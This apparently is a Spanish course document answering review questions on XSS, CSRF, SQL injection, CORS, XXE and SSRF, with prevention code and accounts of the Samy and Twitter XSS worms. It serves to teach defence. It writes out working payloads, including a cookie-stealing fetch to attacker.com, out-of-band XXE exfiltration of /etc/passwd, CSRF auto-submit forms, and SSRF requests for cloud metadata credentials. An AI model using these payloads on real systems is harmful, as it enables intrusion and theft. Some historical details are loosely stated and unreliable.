@@ -1,0 +1,1634 @@
+PRÁCTICA 04 - EXPLOTACIÓN DE VULNERABILIDADES: CROSS-SITE SCRIPTING
+RESPUESTAS A PREGUNTAS DE REFUERZO
+
+================================================================================
+PREGUNTA 1: ¿Qué tan frecuentes son las vulnerabilidades XSS?
+================================================================================
+
+RESPUESTA:
+Las vulnerabilidades XSS son extremadamente frecuentes en aplicaciones web. Según datos recientes:
+
+1. ESTADÍSTICAS OWASP:
+   - En el OWASP Top 10 2021, la categoría de "Injection" (que incluye XSS) ocupa el
+     tercer lugar en riesgo de seguridad
+   - El 94% de las aplicaciones probadas presentaron algún tipo de vulnerabilidad de
+     inyección de código, incluyendo XSS
+
+2. HACKERONE 2021:
+   - El 96% de los hackers éticos trabajan en aplicaciones web
+   - XSS encabeza el crecimiento interanual con un aumento del 23%
+   - Es una de las vulnerabilidades más reportadas en programas de bug bounty
+
+3. PREVALENCIA:
+   - XSS afecta aproximadamente al 60-70% de las aplicaciones web
+   - Es particularmente común en:
+     * Sitios con contenido generado por usuarios (redes sociales, foros)
+     * Aplicaciones web que no sanitizan inputs adecuadamente
+     * Sitios legacy sin actualizaciones de seguridad
+
+4. RAZONES DE SU ALTA FRECUENCIA:
+   - Falta de conocimiento de desarrolladores sobre seguridad
+   - Presión por lanzar productos rápidamente
+   - Complejidad de las aplicaciones web modernas
+   - Múltiples puntos de entrada para datos de usuario
+   - Frameworks que no implementan sanitización por defecto
+
+
+================================================================================
+PREGUNTA 2: ¿Cuál es la diferencia entre XSS y CSRF (Cross-site Request Forgery)?
+================================================================================
+
+RESPUESTA:
+
+XSS (Cross-Site Scripting) y CSRF (Cross-Site Request Forgery) son vulnerabilidades
+diferentes con objetivos y mecanismos distintos:
+
+┌─────────────────┬──────────────────────────┬──────────────────────────┐
+│    ASPECTO      │          XSS             │          CSRF            │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Objetivo        │ Ejecutar código malicioso│ Realizar acciones no     │
+│                 │ en el navegador del      │ autorizadas en nombre    │
+│                 │ usuario                  │ del usuario              │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Confianza       │ Explota la confianza del │ Explota la confianza del │
+│ Explotada       │ usuario en el sitio web  │ sitio web en el usuario  │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Mecanismo       │ Inyección de JavaScript  │ Engañar al usuario para  │
+│                 │ o HTML malicioso         │ enviar requests          │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Ejecución       │ En el navegador de la    │ En el servidor de la     │
+│                 │ víctima                  │ aplicación vulnerable    │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Requisito       │ Vulnerabilidad en la     │ Usuario autenticado +    │
+│                 │ aplicación web           │ request falso            │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Prevención      │ - htmlspecialchars()     │ - Tokens CSRF            │
+│ Principal       │ - Content Security       │ - SameSite cookies       │
+│                 │   Policy (CSP)           │ - Verificar Origin       │
+│                 │ - Validación de input    │ - Re-autenticación       │
+└─────────────────┴──────────────────────────┴──────────────────────────┘
+
+EJEMPLOS:
+
+XSS:
+Un atacante inyecta: <script>alert(document.cookie)</script>
+Resultado: El código se ejecuta en el navegador del usuario, robando su cookie
+
+CSRF:
+Un atacante crea una página con: <img src="http://banco.com/transferir?monto=1000&destino=atacante">
+Resultado: Si el usuario está autenticado en banco.com, se ejecuta la transferencia sin su consentimiento
+
+RELACIÓN:
+XSS puede usarse para bypassear protecciones CSRF, ya que con XSS un atacante puede
+leer tokens CSRF y construir requests válidos.
+
+
+================================================================================
+PREGUNTA 3: ¿Cuál es la diferencia entre XSS y SQL Injection?
+================================================================================
+
+RESPUESTA:
+
+XSS y SQL Injection son ambas vulnerabilidades de inyección, pero atacan diferentes
+componentes de la aplicación:
+
+┌─────────────────┬──────────────────────────┬──────────────────────────┐
+│    ASPECTO      │          XSS             │      SQL INJECTION       │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Objetivo        │ Cliente (navegador)      │ Servidor (base de datos) │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Código          │ JavaScript, HTML         │ SQL                      │
+│ Inyectado       │                          │                          │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Dónde se        │ Navegador del usuario    │ Base de datos del        │
+│ ejecuta         │                          │ servidor                 │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Impacto         │ - Robo de cookies        │ - Robo de datos          │
+│                 │ - Phishing               │ - Modificación de datos  │
+│                 │ - Keylogging             │ - Borrado de información │
+│                 │ - Redirección            │ - Ejecución de comandos  │
+│                 │                          │   (en casos extremos)    │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Afecta a        │ Usuarios del sitio       │ La base de datos y       │
+│                 │                          │ potencialmente el        │
+│                 │                          │ servidor                 │
+├─────────────────┼──────────────────────────┼──────────────────────────┤
+│ Prevención      │ - htmlspecialchars()     │ - Prepared statements    │
+│                 │ - CSP headers            │ - Stored procedures      │
+│                 │ - Validación de input    │ - ORM frameworks         │
+│                 │ - Output encoding        │ - Validación estricta    │
+└─────────────────┴──────────────────────────┴──────────────────────────┘
+
+EJEMPLOS:
+
+SQL INJECTION:
+Input: ' OR '1'='1
+Query resultante: SELECT * FROM users WHERE username='' OR '1'='1' AND password=''
+Resultado: Autenticación bypasseada
+
+XSS:
+Input: <script>fetch('http://attacker.com/?cookie='+document.cookie)</script>
+Resultado: Cookie enviada al atacante cuando el script se ejecuta en el navegador
+
+CLAVE:
+- SQL Injection ataca la CAPA DE DATOS (backend)
+- XSS ataca la CAPA DE PRESENTACIÓN (frontend)
+
+
+================================================================================
+PREGUNTA 4: ¿Cómo funciona un ataque CSRF?
+================================================================================
+
+RESPUESTA:
+
+CSRF (Cross-Site Request Forgery) es un ataque que fuerza a un usuario autenticado
+a ejecutar acciones no deseadas en una aplicación web.
+
+MECANISMO DE ATAQUE:
+
+1. REQUISITOS PREVIOS:
+   - Usuario debe estar autenticado en el sitio víctima
+   - El atacante conoce la estructura de los requests del sitio
+   - La aplicación no valida el origen de los requests
+
+2. PROCESO DEL ATAQUE:
+
+   Paso 1: Usuario inicia sesión en banco.com
+   Paso 2: banco.com crea una cookie de sesión
+   Paso 3: Atacante crea una página maliciosa (evil.com)
+   Paso 4: Usuario visita evil.com (mientras su sesión en banco.com está activa)
+   Paso 5: evil.com contiene código que realiza requests a banco.com
+   Paso 6: El navegador incluye automáticamente la cookie de sesión
+   Paso 7: banco.com procesa el request como si fuera legítimo
+
+3. EJEMPLO PRÁCTICO:
+
+   Sitio vulnerable (banco.com):
+   ```
+   GET /transferir?monto=1000&destino=123456
+   ```
+
+   Página del atacante (evil.com):
+   ```html
+   <html>
+     <body>
+       <h1>¡Ganaste un premio!</h1>
+       <img src="http://banco.com/transferir?monto=10000&destino=atacante123"
+            style="display:none">
+     </body>
+   </html>
+   ```
+
+   Cuando el usuario carga evil.com, su navegador:
+   - Intenta cargar la imagen
+   - Hace un GET request a banco.com
+   - Incluye automáticamente las cookies de banco.com
+   - El servidor procesa la transferencia porque las credenciales son válidas
+
+4. VARIANTES DE CSRF:
+
+   A) GET-based CSRF:
+      ```html
+      <img src="http://victima.com/delete?id=123">
+      <iframe src="http://victima.com/cambiar_password?nueva=hacked">
+      ```
+
+   B) POST-based CSRF:
+      ```html
+      <form action="http://victima.com/transferir" method="POST" id="csrf">
+        <input type="hidden" name="monto" value="10000">
+        <input type="hidden" name="destino" value="atacante">
+      </form>
+      <script>document.getElementById('csrf').submit();</script>
+      ```
+
+5. DEFENSAS CONTRA CSRF:
+
+   a) CSRF Tokens:
+      ```php
+      // Generar
+      $_SESSION['csrf_token'] = bin2hex(random_bytes(32));
+
+      // Validar
+      if (!hash_equals($_SESSION['csrf_token'], $_POST['csrf_token'])) {
+        die('CSRF token inválido');
+      }
+      ```
+
+   b) SameSite Cookies:
+      ```php
+      setcookie('session', $value, [
+        'samesite' => 'Strict'  // o 'Lax'
+      ]);
+      ```
+
+   c) Verificar Headers:
+      ```php
+      if ($_SERVER['HTTP_ORIGIN'] !== 'https://midominio.com') {
+        die('Origen no permitido');
+      }
+      ```
+
+   d) Re-autenticación para acciones sensibles
+   e) CAPTCHA para operaciones críticas
+
+
+================================================================================
+PREGUNTA 5: ¿Cuál es el impacto de un ataque CSRF?
+================================================================================
+
+RESPUESTA:
+
+El impacto de un ataque CSRF puede variar desde menor hasta crítico, dependiendo de
+la funcionalidad comprometida:
+
+1. IMPACTOS DIRECTOS:
+
+   A) FINANCIEROS:
+      - Transferencias bancarias no autorizadas
+      - Compras en línea no deseadas
+      - Cambios en información de facturación
+      - Retiros de cuentas
+      Ejemplo: En 2008, un ataque CSRF contra ING Direct permitió transferencias
+               no autorizadas de fondos
+
+   B) MODIFICACIÓN DE CUENTA:
+      - Cambio de contraseña
+      - Cambio de email de recuperación
+      - Modificación de datos personales
+      - Adición de administradores
+      Resultado: Pérdida total de control sobre la cuenta
+
+   C) ACCIONES NO DESEADAS:
+      - Publicación de contenido (redes sociales)
+      - Envío de mensajes/emails
+      - Modificación de configuraciones
+      - Eliminación de datos
+
+   D) ESCALAMIENTO DE PRIVILEGIOS:
+      - Si el usuario víctima es administrador:
+        * Creación de nuevos administradores
+        * Modificación de permisos
+        * Instalación de código malicioso
+        * Acceso a datos sensibles de todos los usuarios
+
+2. IMPACTOS POR SECTOR:
+
+   BANCA/FINANZAS:
+   - Pérdidas monetarias directas
+   - Fraude transaccional
+   - Daño reputacional
+   Severidad: CRÍTICA
+
+   E-COMMERCE:
+   - Pedidos no autorizados
+   - Cambios en direcciones de envío
+   - Uso de métodos de pago almacenados
+   Severidad: ALTA
+
+   REDES SOCIALES:
+   - Publicación de contenido malicioso/spam
+   - Propagación de malware
+   - Daño reputacional
+   Severidad: MEDIA-ALTA
+
+   SISTEMAS ADMINISTRATIVOS:
+   - Compromiso total del sistema
+   - Instalación de backdoors
+   - Robo masivo de datos
+   Severidad: CRÍTICA
+
+3. IMPACTOS INDIRECTOS:
+
+   - Pérdida de confianza de usuarios
+   - Daño a la reputación de la empresa
+   - Costos legales y de remediación
+   - Sanciones regulatorias (GDPR, etc.)
+   - Pérdida de clientes
+
+4. CASOS REALES:
+
+   - YouTube (2008): CSRF permitió agregar videos a favoritos de usuarios
+   - Netflix (2006): Cambio de dirección de envío de DVDs
+   - TikTok (2020): CSRF permitía manipular cuentas de usuarios
+
+5. EVALUACIÓN DE SEVERIDAD:
+
+   Factores que aumentan el impacto:
+   ✓ Afecta operaciones financieras
+   ✓ Compromete cuentas administrativas
+   ✓ No requiere interacción compleja del usuario
+   ✓ Es difícil de detectar
+   ✓ Puede automatizarse para ataques masivos
+
+CONCLUSIÓN:
+El impacto de CSRF puede ser devastador, especialmente cuando compromete funciones
+críticas como transferencias de dinero, cambios de contraseña o acciones
+administrativas. Por eso es esencial implementar protecciones CSRF en todas las
+aplicaciones web modernas.
+
+
+================================================================================
+PREGUNTA 6: ¿Qué es CORS (Cross-Origin Resource Sharing)?
+================================================================================
+
+RESPUESTA:
+
+CORS (Cross-Origin Resource Sharing) es un mecanismo de seguridad implementado por
+los navegadores web que controla cómo los recursos de un dominio pueden ser
+solicitados desde otro dominio.
+
+1. MISMO ORIGEN (SAME-ORIGIN POLICY):
+
+   Por defecto, los navegadores implementan la política del mismo origen:
+
+   ¿Qué es el "mismo origen"?
+   Mismo origen = Mismo protocolo + Mismo dominio + Mismo puerto
+
+   Ejemplos:
+   ✓ https://ejemplo.com/page1 y https://ejemplo.com/page2 → MISMO ORIGEN
+   ✗ https://ejemplo.com y http://ejemplo.com → DIFERENTE (protocolo)
+   ✗ https://ejemplo.com y https://api.ejemplo.com → DIFERENTE (subdominio)
+   ✗ https://ejemplo.com:443 y https://ejemplo.com:8080 → DIFERENTE (puerto)
+
+2. ¿POR QUÉ EXISTE CORS?
+
+   Problema: Las APIs modernas necesitan compartirse entre dominios diferentes
+   Solución: CORS permite excepciones controladas a la política del mismo origen
+
+   Sin CORS:
+   ```javascript
+   // Desde https://frontend.com
+   fetch('https://api.backend.com/data')  // ❌ BLOQUEADO
+   ```
+
+   Con CORS configurado:
+   ```javascript
+   // Desde https://frontend.com
+   fetch('https://api.backend.com/data')  // ✓ PERMITIDO
+   ```
+
+3. CÓMO FUNCIONA CORS:
+
+   A) REQUEST SIMPLE:
+      Cliente → Servidor
+      GET /api/data
+      Origin: https://frontend.com
+
+      Servidor → Cliente
+      Access-Control-Allow-Origin: https://frontend.com
+      Access-Control-Allow-Credentials: true
+
+   B) REQUEST PREFLIGHT (para requests complejos):
+
+      Fase 1 - OPTIONS (preflight):
+      Cliente → Servidor
+      OPTIONS /api/data
+      Origin: https://frontend.com
+      Access-Control-Request-Method: POST
+      Access-Control-Request-Headers: Content-Type
+
+      Servidor → Cliente
+      Access-Control-Allow-Origin: https://frontend.com
+      Access-Control-Allow-Methods: POST, GET, OPTIONS
+      Access-Control-Allow-Headers: Content-Type
+      Access-Control-Max-Age: 86400
+
+      Fase 2 - REQUEST REAL:
+      Solo si el preflight fue exitoso
+
+4. HEADERS CORS PRINCIPALES:
+
+   SERVIDOR (respuesta):
+   ```
+   Access-Control-Allow-Origin: https://frontend.com  (o * para todos)
+   Access-Control-Allow-Methods: GET, POST, PUT, DELETE
+   Access-Control-Allow-Headers: Content-Type, Authorization
+   Access-Control-Allow-Credentials: true
+   Access-Control-Max-Age: 3600
+   ```
+
+5. CONFIGURACIÓN EN PHP:
+
+   ```php
+   // Permitir origen específico
+   header('Access-Control-Allow-Origin: https://frontend.com');
+
+   // Permitir credenciales
+   header('Access-Control-Allow-Credentials: true');
+
+   // Permitir métodos
+   header('Access-Control-Allow-Methods: GET, POST, PUT, DELETE');
+
+   // Permitir headers
+   header('Access-Control-Allow-Headers: Content-Type, Authorization');
+
+   // Manejar preflight
+   if ($_SERVER['REQUEST_METHOD'] === 'OPTIONS') {
+     http_response_code(204);
+     exit;
+   }
+   ```
+
+6. PELIGROS DE CORS MAL CONFIGURADO:
+
+   ⚠️ PELIGROSO:
+   ```php
+   header('Access-Control-Allow-Origin: *');
+   header('Access-Control-Allow-Credentials: true');
+   ```
+   Problema: Permite que cualquier sitio acceda con credenciales
+
+   ⚠️ PELIGROSO:
+   ```php
+   $origin = $_SERVER['HTTP_ORIGIN'];
+   header("Access-Control-Allow-Origin: $origin");
+   ```
+   Problema: Refleja cualquier origen sin validación
+
+   ✓ SEGURO:
+   ```php
+   $allowed = ['https://frontend.com', 'https://app.frontend.com'];
+   $origin = $_SERVER['HTTP_ORIGIN'] ?? '';
+   if (in_array($origin, $allowed)) {
+     header("Access-Control-Allow-Origin: $origin");
+   }
+   ```
+
+7. CORS vs CSRF:
+
+   - CORS: Controla acceso a recursos entre dominios
+   - CSRF: Ataque que explota la confianza del servidor en el usuario
+
+   CORS NO PROTEGE contra CSRF. Son mecanismos diferentes con propósitos diferentes.
+
+8. CASOS DE USO:
+
+   - APIs RESTful públicas
+   - Microservicios con diferentes dominios
+   - Aplicaciones SPA que consumen APIs
+   - CDNs para recursos estáticos
+
+
+================================================================================
+PREGUNTA 7: ¿Cómo funciona un XXE (XML External Entity Injection)?
+================================================================================
+
+RESPUESTA:
+
+XXE (XML External Entity Injection) es una vulnerabilidad que permite a atacantes
+interferir con el procesamiento de datos XML de una aplicación.
+
+1. FUNDAMENTOS DE XML Y ENTIDADES:
+
+   XML básico:
+   ```xml
+   <?xml version="1.0"?>
+   <user>
+     <name>Juan</name>
+     <email>juan@example.com</email>
+   </user>
+   ```
+
+   XML con Entidad Externa:
+   ```xml
+   <?xml version="1.0"?>
+   <!DOCTYPE foo [
+     <!ENTITY xxe SYSTEM "file:///etc/passwd">
+   ]>
+   <user>
+     <name>&xxe;</name>
+   </user>
+   ```
+
+2. CÓMO FUNCIONA XXE:
+
+   Paso 1: Aplicación acepta input XML
+   Paso 2: Parser XML procesa el documento
+   Paso 3: Parser resuelve entidades externas (si está habilitado)
+   Paso 4: Atacante define entidad que apunta a archivo/recurso
+   Paso 5: Parser lee y retorna el contenido
+
+3. TIPOS DE ATAQUES XXE:
+
+   A) LECTURA DE ARCHIVOS LOCALES:
+      ```xml
+      <?xml version="1.0"?>
+      <!DOCTYPE data [
+        <!ENTITY file SYSTEM "file:///etc/passwd">
+      ]>
+      <data>&file;</data>
+      ```
+      Resultado: Contenido de /etc/passwd expuesto
+
+   B) SSRF (Server-Side Request Forgery):
+      ```xml
+      <?xml version="1.0"?>
+      <!DOCTYPE data [
+        <!ENTITY ssrf SYSTEM "http://internal-server/admin">
+      ]>
+      <data>&ssrf;</data>
+      ```
+      Resultado: Acceso a sistemas internos
+
+   C) DENEGACIÓN DE SERVICIO (Billion Laughs):
+      ```xml
+      <?xml version="1.0"?>
+      <!DOCTYPE lolz [
+        <!ENTITY lol "lol">
+        <!ENTITY lol1 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+        <!ENTITY lol2 "&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;">
+        <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+      ]>
+      <data>&lol3;</data>
+      ```
+      Resultado: Explosión exponencial de entidades, agota memoria
+
+   D) EXFILTRACIÓN DE DATOS (Out-of-Band):
+      ```xml
+      <?xml version="1.0"?>
+      <!DOCTYPE data [
+        <!ENTITY % file SYSTEM "file:///etc/passwd">
+        <!ENTITY % dtd SYSTEM "http://attacker.com/evil.dtd">
+        %dtd;
+      ]>
+      <data>&send;</data>
+      ```
+
+      evil.dtd en attacker.com:
+      ```xml
+      <!ENTITY % all "<!ENTITY send SYSTEM 'http://attacker.com/?data=%file;'>">
+      %all;
+      ```
+
+4. IMPACTO DE XXE:
+
+   - Lectura de archivos confidenciales (contraseñas, claves, código fuente)
+   - SSRF para acceder a sistemas internos
+   - Denegación de servicio
+   - Ejecución remota de código (en casos específicos)
+   - Port scanning de red interna
+
+5. EJEMPLO VULNERABLE EN PHP:
+
+   ```php
+   <?php
+   // CÓDIGO VULNERABLE
+   $xml = file_get_contents('php://input');
+   $dom = new DOMDocument();
+   $dom->loadXML($xml, LIBXML_NOENT | LIBXML_DTDLOAD);  // ❌ PELIGROSO
+
+   echo $dom->saveXML();
+   ?>
+   ```
+
+6. PREVENCIÓN DE XXE:
+
+   A) PHP:
+      ```php
+      <?php
+      $xml = file_get_contents('php://input');
+      $dom = new DOMDocument();
+
+      // Deshabilitar entidades externas
+      libxml_disable_entity_loader(true);
+
+      // Cargar XML sin procesar entidades
+      $dom->loadXML($xml, LIBXML_NONET);  // ✓ SEGURO
+
+      echo $dom->saveXML();
+      ?>
+      ```
+
+   B) Python:
+      ```python
+      import defusedxml.ElementTree as ET
+
+      # Usar biblioteca segura
+      tree = ET.parse('data.xml')  # ✓ SEGURO
+      ```
+
+   C) Java:
+      ```java
+      DocumentBuilderFactory dbf = DocumentBuilderFactory.newInstance();
+
+      // Deshabilitar DTDs
+      dbf.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
+
+      // Deshabilitar entidades externas
+      dbf.setFeature("http://xml.org/sax/features/external-general-entities", false);
+      dbf.setFeature("http://xml.org/sax/features/external-parameter-entities", false);
+
+      DocumentBuilder db = dbf.newDocumentBuilder();
+      ```
+
+7. CASOS REALES:
+
+   - Facebook (2014): XXE permitía leer archivos del servidor
+   - Google (2014): XXE en diferentes servicios
+   - Múltiples CVEs en aplicaciones empresariales (SAP, Oracle, etc.)
+
+8. ALTERNATIVAS SEGURAS:
+
+   - Usar JSON en lugar de XML cuando sea posible
+   - Si se debe usar XML, usar parsers seguros
+   - Validar y sanitizar todo input XML
+   - Implementar listas blancas de DTDs permitidos
+   - Mantener libraries actualizadas
+
+
+================================================================================
+PREGUNTA 8: ¿Qué es SSRF (Server-Side Request Forgery)?
+================================================================================
+
+RESPUESTA:
+
+SSRF (Server-Side Request Forgery) es una vulnerabilidad que permite a un atacante
+hacer que el servidor realice requests HTTP a dominios arbitrarios, incluyendo
+recursos internos no accesibles desde internet.
+
+1. CONCEPTO BÁSICO:
+
+   Flujo Normal:
+   Cliente → Servidor → Recurso Legítimo
+
+   Ataque SSRF:
+   Atacante → Servidor Vulnerable → Recursos Internos/Externos
+
+   El servidor actúa como proxy involuntario para el atacante.
+
+2. CÓMO FUNCIONA SSRF:
+
+   Código Vulnerable (PHP):
+   ```php
+   <?php
+   // Aplicación permite descargar imágenes desde URL
+   $url = $_GET['url'];
+   $image = file_get_contents($url);  // ❌ VULNERABLE
+
+   header('Content-Type: image/jpeg');
+   echo $image;
+   ?>
+   ```
+
+   Uso Normal:
+   ```
+   GET /download?url=https://cdn.example.com/image.jpg
+   ```
+
+   Ataque SSRF:
+   ```
+   GET /download?url=http://localhost:8080/admin
+   GET /download?url=http://169.254.169.254/latest/meta-data/
+   GET /download?url=file:///etc/passwd
+   ```
+
+3. TIPOS DE SSRF:
+
+   A) BASIC SSRF:
+      Acceso directo a recursos internos
+      ```
+      http://vulnerable.com/fetch?url=http://internal-api/secret
+      ```
+
+   B) BLIND SSRF:
+      No se recibe respuesta directa, pero se pueden inferir resultados
+      ```
+      http://vulnerable.com/ping?url=http://attacker.com/log
+      ```
+
+   C) SEMI-BLIND SSRF:
+      Respuesta limitada (ej: solo código HTTP, tiempo de respuesta)
+
+4. OBJETIVOS COMUNES:
+
+   A) METADATA DE CLOUD:
+      ```
+      # AWS
+      http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+      # Google Cloud
+      http://metadata.google.internal/computeMetadata/v1/
+
+      # Azure
+      http://169.254.169.254/metadata/instance?api-version=2021-02-01
+      ```
+      Resultado: Credenciales de cloud, tokens de acceso
+
+   B) SERVICIOS INTERNOS:
+      ```
+      http://localhost:8080/admin
+      http://192.168.1.1/router-admin
+      http://internal-db:5432/
+      ```
+
+   C) PORT SCANNING:
+      ```
+      http://vulnerable.com/fetch?url=http://192.168.1.1:22
+      http://vulnerable.com/fetch?url=http://192.168.1.1:80
+      http://vulnerable.com/fetch?url=http://192.168.1.1:3306
+      ```
+      Resultado: Mapa de puertos abiertos en red interna
+
+   D) FILE PROTOCOL:
+      ```
+      file:///etc/passwd
+      file:///var/www/html/config.php
+      file:///C:/Windows/System32/drivers/etc/hosts
+      ```
+
+5. TÉCNICAS DE BYPASS:
+
+   A) ENCODING/OBFUSCACIÓN:
+      ```
+      # Decimal
+      http://2130706433/ = http://127.0.0.1/
+
+      # Hexadecimal
+      http://0x7f000001/ = http://127.0.0.1/
+
+      # Octal
+      http://0177.0.0.1/ = http://127.0.0.1/
+
+      # URL encoding
+      http://127.0.0.1/ = http://%31%32%37%2e%30%2e%30%2e%31/
+      ```
+
+   B) DNS REBINDING:
+      Dominio que primero resuelve a IP pública, luego a IP privada
+
+   C) REDIRECTS:
+      ```
+      http://attacker.com/redirect-to-localhost
+      ```
+
+   D) ALTERNATIVE PROTOCOLS:
+      ```
+      gopher://internal-server:11211/stats
+      dict://internal-server:6379/info
+      ```
+
+6. IMPACTO DE SSRF:
+
+   CRÍTICO:
+   - Acceso a metadata de cloud → Compromiso total de infraestructura
+   - Acceso a servicios internos sin autenticación
+   - Ejecución de código en servicios internos
+
+   ALTO:
+   - Lectura de archivos locales
+   - Port scanning de red interna
+   - Bypass de firewalls/ACLs
+
+   MEDIO:
+   - Denegación de servicio
+   - Información disclosure
+
+7. PREVENCIÓN DE SSRF:
+
+   A) VALIDACIÓN DE INPUT:
+      ```php
+      <?php
+      $url = $_GET['url'];
+
+      // Lista blanca de dominios
+      $allowed = ['cdn.example.com', 'images.example.com'];
+      $host = parse_url($url, PHP_URL_HOST);
+
+      if (!in_array($host, $allowed)) {
+        die('Dominio no permitido');
+      }
+
+      // Validar scheme
+      $scheme = parse_url($url, PHP_URL_SCHEME);
+      if (!in_array($scheme, ['http', 'https'])) {
+        die('Protocolo no permitido');
+      }
+
+      // Validar que no sea IP privada
+      $ip = gethostbyname($host);
+      if (filter_var($ip, FILTER_VALIDATE_IP, FILTER_FLAG_NO_PRIV_RANGE | FILTER_FLAG_NO_RES_RANGE) === false) {
+        die('IP privada no permitida');
+      }
+
+      $content = file_get_contents($url);
+      ?>
+      ```
+
+   B) NETWORK SEGMENTATION:
+      - Separar servidores web de servicios internos
+      - Usar firewalls para limitar conexiones outbound
+      - Deshabilitar protocolos innecesarios (gopher, file, etc.)
+
+   C) USAR BIBLIOTECAS SEGURAS:
+      ```php
+      // Usar cURL con opciones seguras
+      $ch = curl_init();
+      curl_setopt($ch, CURLOPT_URL, $url);
+      curl_setopt($ch, CURLOPT_PROTOCOLS, CURLPROTO_HTTP | CURLPROTO_HTTPS);
+      curl_setopt($ch, CURLOPT_REDIR_PROTOCOLS, CURLPROTO_HTTP | CURLPROTO_HTTPS);
+      curl_setopt($ch, CURLOPT_FOLLOWLOCATION, false);
+      $result = curl_exec($ch);
+      ```
+
+   D) RESPONSE VALIDATION:
+      - Validar Content-Type esperado
+      - Limitar tamaño de respuesta
+      - Timeout corto
+
+8. CASOS REALES:
+
+   - Capital One (2019): SSRF → metadata → credenciales AWS → 100M registros robados
+   - Shopify (2017): SSRF permitía acceder a servicios internos
+   - Verizon (2020): SSRF en servicio de previsualización de URLs
+
+
+================================================================================
+PREGUNTA 9: Investiga tres ataques famosos relacionados con XSS
+================================================================================
+
+RESPUESTA:
+
+ATAQUE 1: SAMY WORM - MySpace (2005)
+================================================================================
+
+CONTEXTO:
+MySpace era la red social más grande del mundo en 2005 con 500 millones de usuarios.
+
+EL ATAQUE:
+- Creado por Samy Kamkar, un programador de 19 años
+- Explotó una vulnerabilidad XSS almacenado en perfiles de MySpace
+- Objetivo: Convertirse en el usuario con más amigos
+
+TÉCNICA:
+```javascript
+// Versión simplificada del worm
+<div id="mycode" style="display:none">
+  <script>
+  // Agregar a Samy como amigo
+  // Copiar este código al perfil del visitante
+  // Enviar request AJAX para modificar perfil
+  </script>
+</div>
+```
+
+MySpace bloqueaba palabras como "javascript", "script", "onload". Samy usó:
+- División de strings: "java" + "script"
+- Encoding alternativo: eval(String.fromCharCode(...))
+- CSS para ocultar el código
+- AJAX para propagación automática
+
+PROPAGACIÓN:
+- Día 1: Samy publica el código en su perfil
+- Cualquier persona que visitaba su perfil:
+  1. Automáticamente agregaba a Samy como amigo
+  2. Agregaba "but most of all, samy is my hero" a su perfil
+  3. Copiaba el worm a su propio perfil
+- Crecimiento exponencial: 1 → 1,000 → 1,000,000 de perfiles infectados
+- En menos de 20 horas: Más de 1 MILLÓN de amigos
+
+CONSECUENCIAS:
+- MySpace tuvo que cerrar el sitio temporalmente
+- Samy fue arrestado por el FBI
+- Condenado a 3 años de libertad condicional
+- Prohibición de usar computadoras durante ese tiempo
+- Multa y servicio comunitario
+
+LECCIONES:
+- Primera demostración masiva de un worm XSS
+- Mostró el potencial de propagación viral de XSS
+- Causó que MySpace y otras redes sociales mejoraran sus defensas XSS
+- Samy después se convirtió en investigador de seguridad reconocido
+
+LEGADO:
+- Inspiró investigación en "self-propagating XSS" (worms XSS)
+- Caso de estudio en cursos de seguridad web
+- Demostró que XSS no es solo "mostrar alertas"
+
+
+ATAQUE 2: XSS EN TWITTER - 2010 (Ataque del "Rainbow Tweet")
+================================================================================
+
+CONTEXTO:
+Twitter con millones de usuarios activos, incluyendo celebridades, políticos y empresas.
+
+EL ATAQUE:
+- 21 de septiembre de 2010
+- Explotación de vulnerabilidad XSS en el cliente web de Twitter
+- Conocido como "Ataque del Rainbow Tweet" o "StalkDaily Worm"
+
+TÉCNICA:
+El payload XSS se ejecutaba al pasar el mouse sobre un tweet:
+```javascript
+<script>
+// Código malicioso en atributo onmouseover
+// Se ejecuta solo con pasar el mouse sobre el tweet
+</script>
+```
+
+URL maliciosa codificada en el tweet:
+```
+http://example.com/@"onmouseover="alert('XSS')"
+```
+
+Twitter no sanitizaba correctamente el símbolo @ en URLs, permitiendo inyectar
+eventos JavaScript.
+
+PROPAGACIÓN:
+Fase 1 - Prueba de concepto:
+- Usuarios de seguridad probaron el exploit
+- Tweets con efectos visuales (rainbows, colores)
+- Propagación inicial: ~100 usuarios
+
+Fase 2 - Explotación maliciosa:
+- Atacantes crearon versiones auto-replicantes
+- Al pasar el mouse sobre un tweet infectado:
+  1. Se ejecutaba JavaScript
+  2. Automáticamente posteaba el tweet malicioso desde la cuenta del usuario
+  3. Redirigía a sitios de spam/malware
+
+Fase 3 - Explosión:
+- Miles de cuentas comprometidas en minutos
+- Incluyendo cuentas verificadas de celebridades y medios
+- Trending topic mundial
+
+VÍCTIMAS NOTABLES:
+- Sarah Brown (esposa del Primer Ministro británico)
+- BBC, The Guardian y otros medios
+- Cientos de miles de usuarios regulares
+
+IMPACTO:
+- Twitter tuvo que parchear urgentemente (30 minutos)
+- Millones de usuarios potencialmente afectados
+- Sitios de phishing recibieron tráfico masivo
+- Daño reputacional para Twitter
+
+CONSECUENCIAS:
+- Twitter implementó Content Security Policy (CSP)
+- Mejora en procesos de sanitización de URLs
+- Auditorías de seguridad más frecuentes
+- Bug bounty program ampliado
+
+ANÁLISIS TÉCNICO:
+Vulnerable:
+```javascript
+// Twitter renderizaba:
+<a href="http://example.com/@" onmouseover="alert('XSS')" ">...</a>
+```
+
+Corregido:
+```javascript
+// Sanitización adecuada:
+$url = htmlspecialchars($url, ENT_QUOTES, 'UTF-8');
+```
+
+LECCIONES:
+- XSS puede propagarse viralmente en redes sociales
+- Eventos como "onmouseover" son vectores peligrosos (no requieren click)
+- La sanitización debe cubrir TODOS los contextos (HTML, atributos, JavaScript)
+- Impacto en marcas puede ser devastador
+
+
